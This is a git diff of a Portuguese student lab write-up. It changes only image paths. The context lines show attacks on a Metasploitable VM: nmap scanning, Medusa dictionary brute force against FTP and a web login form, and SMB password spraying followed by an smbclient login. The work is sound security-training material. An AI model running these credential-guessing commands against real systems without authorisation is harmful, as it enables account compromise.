@@ -12,14 +12,14 @@ Depois de instalar e fazer algumas configurações nas MV, foi a hora de entrar 
 ```bash
 usando o comando ifconfig
 ```
-![Metasploitable](imagens/01-Metasploitable-configurado.png)
+![Metasploitable](Imagens/01-Metasploitable-configurado.png)
 
 Depois disso entrei no Kali linux e fui testar para ver se as máquinas estavam se conectando 
 com o comando
 ```bash
 ping -c 4 numero do ip
 ```
-![Nmap](imagens/02 Máquinas-conectadas)
+![Nmap](Imagens/02-Máquinas-conectadas)
 # Prática FTP
 
 Depois de tudo configurado e funcionando foi a hora de usar o Nmap para descobrir portar
@@ -28,7 +28,7 @@ abertas do sistema, usando o comando
 ```bash
 nmap -sV -p 21,22,80,445,139 192.168.56.101
 ```
-![Nmap](imagens/03-Porta-com-Nmap)
+![Nmap](Imagens/03-Porta-com-Nmap)
 
 Depois de saber as portas abertas, fui tentar descobrir o login do FTP usando brute force baseado em dicionário,
 para isso usamos o comando 
@@ -36,12 +36,12 @@ para isso usamos o comando
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -m FTP -t 6
 ```
-![FTP](imagens/04-Descobrindo-usuario-FTP)
+![FTP](Imagens/04-Descobrindo-usuario-FTP)
 
 Com o succes do comando da medusa conseguimos saber qual o login e senha da aplicação,
 permitindo assim fazer o login.
 
-![FTP](imagens/05-Login-FTP)
+![FTP](Imagens/05-Login-FTP)
 
 # Prática BRUTE FORCE FORM
 
@@ -56,7 +56,7 @@ medusa -h 192.168.56.101 -U users.txt -P pass.txt -m http \
 -m FORM: 'username=^USER^&password=^PASS^&Login=Login' \
 -m 'Fail=Login failed' -t 6
 ```
-![FORM](imagens/06-Brut-force-form)
+![FORM](Imagens/06-Brut-force-form)
 
 Depois disso se o usuario e a senha estiver dentro dessa wordlist, a medusa já vai nos retornar qual o login,
 lembrando que normalmente é o primeiro 'succes' pois depois do primeiro, todos os outros vão dar tambem, por já
@@ -76,14 +76,14 @@ para tentar descobrir qual o login do usuario, para isso usamos o comando:
 ```bash
 medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
 ```
-![SMB](imagens/07-Descobrindo-usuario-SMB)
+![SMB](Imagens/07-Descobrindo-usuario-SMB)
 
 Se a medusa conseguir descobrir a partir das wordlist, é só fazer o login no servidor, com o comando:
 
 ```bash
 smbclient -L //192.168.56.101 -U msfadim
 ```
-![SMB](imagens/08/Login-SMB)
+![SMB](Imagens/08/Login-SMB)
 
 
 
